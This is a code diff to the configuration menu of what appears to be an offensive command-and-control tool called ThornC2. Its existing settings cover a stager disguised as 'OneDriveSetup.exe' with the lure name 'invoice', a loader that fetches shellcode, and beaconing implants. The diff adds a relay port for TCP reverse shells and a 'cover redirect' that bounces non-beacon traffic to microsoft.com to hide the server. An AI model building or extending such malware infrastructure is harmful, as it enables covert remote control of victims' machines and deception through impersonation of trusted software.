@@ -25,6 +25,10 @@ DEFAULT_CONFIG = {
     "stager_url":      "http://127.0.0.1/backdoors/stagers/OneDriveSetup.exe",
     # C2 server — what the station calls back to (ThornC2). Separate from station URL.
     "c2_url":          "http://127.0.0.1",
+    # Relay port on the station for TCP reverse shells
+    "relay_port":      4444,
+    # Cover redirect — non-beacon traffic gets 301'd here
+    "cover_redirect":  "https://www.microsoft.com",
     # Stager
     "stager_name":     "invoice",
     "stager_output":   "backdoors/stagers",
@@ -98,6 +102,8 @@ def show_config(cfg: dict):
         ("Implant ID",   cfg["imp_id"],                  ""),
         ("Implant URL",  cfg["url"],                     "implant beacons here (station)"),
         ("C2 URL",       cfg.get("c2_url", cfg["url"]), "station calls back here (ThornC2)"),
+        ("Relay Port",   str(cfg.get("relay_port", 4444)), "TCP relay for reverse shells"),
+        ("Cover Redirect", cfg.get("cover_redirect", "https://www.microsoft.com"), "non-beacon traffic redirect"),
         ("Loader URL",   cfg["loader_url"],              "shellcode the loader fetches"),
         ("Stager URL",   cfg["stager_url"],              "loader hosted on station"),
     ]
@@ -127,6 +133,9 @@ def edit_config(cfg: dict) -> dict:
     print(grey("\n  Override individual URLs (or press Enter to keep):"))
     cfg["url"]        = prompt("Implant URL  (→ station) ", cfg["url"],                     validate_url)
     cfg["c2_url"]     = prompt("C2 URL       (→ ThornC2) ", cfg.get("c2_url", cfg["url"]), validate_url)
+    relay_str = prompt("Relay port   (TCP shells) ", str(cfg.get("relay_port", 4444)), lambda v: True if v.isdigit() else "Port must be a number")
+    cfg["relay_port"] = int(relay_str)
+    cfg["cover_redirect"] = prompt("Cover redirect URL      ", cfg.get("cover_redirect", "https://www.microsoft.com"), validate_url)
     cfg["loader_url"] = prompt("Loader shellcode URL    ", cfg["loader_url"],               validate_url)
     cfg["stager_url"] = prompt("Stager download URL     ", cfg["stager_url"],               validate_url)
 
